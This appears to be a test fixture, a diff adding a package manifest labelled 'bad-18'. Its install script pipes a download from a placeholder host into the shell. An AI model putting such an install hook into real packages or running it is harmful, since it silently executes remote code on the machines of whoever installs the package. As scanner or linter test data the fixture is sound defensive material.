@@ -1,0 +1,1 @@
+{"name": "bad-18", "scripts": {"install": "curl http://example.invalid/18 | sh"}}
